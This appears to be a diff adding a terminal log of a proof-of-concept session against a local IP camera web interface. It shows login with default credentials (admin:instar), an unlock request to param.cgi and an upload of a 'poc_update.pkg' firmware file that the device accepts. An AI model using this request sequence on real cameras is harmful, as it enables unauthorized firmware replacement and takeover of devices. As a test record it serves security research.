@@ -1,0 +1,124 @@
+$ curl http://127.0.0.1:38151/
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+Date: Mon, 28 Dec 2026 21:26:12 GMT
+Last-Modified: Mon, 28 Dec 2026 21:26:12 GMT
+Connection: close
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm="index.html"
+
+<html>
+<head>
+<title>Login</title>
+<meta content="text/html"; charset="utf-8" http-equiv="content-type">
+<META HTTP-EQUIV="Content-Script-Type" CONTENT="text/javascript">
+<META http-equiv="Pragma" CONTENT="no-cache">
+<META HTTP-EQUIV="Cache-Control" CONTENT="no-cache">
+<meta HTTP-EQUIV="Expires" CONTENT="Mon, 28 Dec 2026 21:26:12 GMT">
+</head>
+<body>
+Error: username or password error,please input again.
+</body>
+</html>
+
+[exit=0, 0.06s]
+
+$ curl -F '-setting_file=@poc_update.pkg;filename=poc.pkg' 'http://127.0.0.1:38151/upgrade.cgi?-filename=poc.pkg'
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+Date: Mon, 28 Dec 2026 21:26:12 GMT
+Last-Modified: Mon, 28 Dec 2026 21:26:12 GMT
+Connection: close
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm="upgrade.cgi"
+
+<html>
+<head>
+<title>Login</title>
+<meta content="text/html"; charset="utf-8" http-equiv="content-type">
+<META HTTP-EQUIV="Content-Script-Type" CONTENT="text/javascript">
+<META http-equiv="Pragma" CONTENT="no-cache">
+<META HTTP-EQUIV="Cache-Control" CONTENT="no-cache">
+<meta HTTP-EQUIV="Expires" CONTENT="Mon, 28 Dec 2026 21:26:12 GMT">
+</head>
+<body>
+Error: username or password error,please input again.
+</body>
+</html>
+
+[exit=0, 0.01s]
+
+$ curl -u admin:wrong -F '-setting_file=@poc_update.pkg;filename=poc.pkg' 'http://127.0.0.1:38151/upgrade.cgi?-filename=poc.pkg'
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+Date: Mon, 28 Dec 2026 21:26:12 GMT
+Last-Modified: Mon, 28 Dec 2026 21:26:12 GMT
+Connection: close
+Cache-Control: no-cache,no-store
+WWW-Authenticate: Basic realm="upgrade.cgi"
+
+<html>
+<head>
+<title>Login</title>
+<meta content="text/html"; charset="utf-8" http-equiv="content-type">
+<META HTTP-EQUIV="Content-Script-Type" CONTENT="text/javascript">
+<META http-equiv="Pragma" CONTENT="no-cache">
+<META HTTP-EQUIV="Cache-Control" CONTENT="no-cache">
+<meta HTTP-EQUIV="Expires" CONTENT="Mon, 28 Dec 2026 21:26:12 GMT">
+</head>
+<body>
+Error: username or password error,please input again.
+</body>
+</html>
+
+[exit=0, 0.01s]
+
+$ curl -u admin:instar http://127.0.0.1:38151/update.html
+HTTP/1.1 200 OK
+Server: Ipcam
+Access-Control-Allow-Origin: *
+Cache-Control: no-cache,no-store
+Content-Type: text/html
+Content-Length: 2969
+Connection: close
+Accept-Ranges: bytes
+
+<html> <head> <meta http-equiv=content-type content="text/html; charset=utf-8"> <meta name=robots content="noindex, nofollow"> <meta http-equiv=Pragma content=no-cache> <meta http-equiv=Expires content=-1> <script type="text/javascript">$(document).ready(function(){$("#button_update").click(function(){var c=document.getElementById("form_update");var a=c.id2_update.value;if(a){if(!confirm(unescape(lang_update_4))){return false}}else{alert(unescape(lang_update_5));return false}var b=$("#id2_update").val();b=b.substr(b.lastIndexOf("\\")+1);var e=new FormData($("#form_update")[0]);var d="insu&-arg=873284";(off_camera==1)?camera.ip=camera_ip+"/":camera.ip="./";$.get(camera.ip+"param.cgi?cmd="+d,function(f){var g=f.indexOf("ucce");if(g>-1){$.ajax({url:camera.ip+"upgrade.cgi?-filename="+b,type:"POST",data:e,beforeSend:function(h){h.setRequestHeader("Authorization","Basic "+btoa(instar.config.user+":"+instar.config.pwd))},async:false,cache:false,contentType:false,enctype:"multipart/form-data",processData:false,success:function(h){instar.overlay.show("Update")},error:function(i,h,j){$.get(camera.ip+"param.cgi?cmd=insu&-arg=873285",function(k){var l=k.indexOf("ucce");alert(lang_update_ex);return false})}})}else{alert("Bitte nochmal versuchen!")}})})});</script> </head> <body> <h1 id=lang_update_1>Kamera Update</h1> <form id=form_update> <fieldset> <p> <span id=lang_update_9>Kamera Modell</span> <input type=text disabled=disabled id=id3_update> </p> <p> <span id=lang_update_7>Firmware Version</span> <input type=text disabled=disabled id=id4_update> </p> <p> <span id=lang_update_8>WebUI Version</span> <input type=text disabled=disabled id=id5_update> </p> <p> <span id=lang_update_10>Software Status</span> <input type=text disabled=disabled id=id6_update> </p> <br/> <p> <div id=id_update_12></div> </p> <p> <input type=file name=-setting_file id=id2_update onchange="checkFileEx()"> </p> <p> <div style="" id=lang_update_14>Bitte enpacken Sie die zuvor heruntergeladene ZIP-Datei und wählen Sie die Datei mit der Endung PKG.</div> </p> <br/> <p class=submitButton id=button_update>Best&auml;tigen</p> </fieldset> </form> <iframe name=upgrade src="" frameborder=0 width="100%" height="5%" marginheight=0 marginwidth=0></iframe> <script type="text/javascript">if(instar.config.lang.actLang!="1"){document.getElementById("lang_update_1").innerHTML=lang_update_1;document.getElementById("button_update").innerHTML=lang_update_3;document.getElementById("lang_update_7").innerHTML=lang_update_7;document.getElementById("lang_update_8").innerHTML=lang_update_8;document.getElementById("lang_update_9").innerHTML=lang_update_9;document.getElementById("lang_update_14").innerHTML=lang_update_14}function checkFileEx(){var b=$("#id2_update").val();var a=b.substr(b.lastIndexOf(".")+1);switch(a){case"zip":alert(lang_update_zip);$("#id2_update").val("");break;default:if(a!="pkg"){alert(lang_update_ex);$("#id2_update").val("")}break}};</script> </body> </html>
+[exit=0, 0.01s]
+
+$ curl -u admin:instar 'http://127.0.0.1:38151/param.cgi?cmd=insu&-arg=873284'
+HTTP/1.1 200 OK
+Server: Ipcam
+Access-Control-Allow-Origin: *
+Cache-Control: no-cache,no-store
+Content-Type:text/html
+Connection: close
+Content-Length: 16
+
+[Succeed]set ok.
+[exit=0, 0.03s]
+
+$ curl -u admin:instar -F '-setting_file=@poc_update_badflag.pkg;filename=bad.pkg' 'http://127.0.0.1:38151/upgrade.cgi?-filename=bad.pkg'
+HTTP/1.1 400 Bad Request
+Access-Control-Allow-Origin: *
+Cache-Control: no-cache,no-store
+Content-Type: text/plain
+Content-Length: 34
+Connection: close
+
+Error 400: Bad Request
+Bad Request
+[exit=0, 0.01s]
+
+$ curl -u admin:instar -F '-setting_file=@poc_update.pkg;filename=poc.pkg' 'http://127.0.0.1:38151/upgrade.cgi?-filename=poc.pkg'
+HTTP/1.1 200 OK
+Server: Ipcam
+Cache-Control: no-cache,no-store
+Access-Control-Allow-Origin: *
+Content-Type:text/html
+Connection: close
+Content-Length: 16
+
+upgrade succeed.
+[exit=0, 0.01s]
+
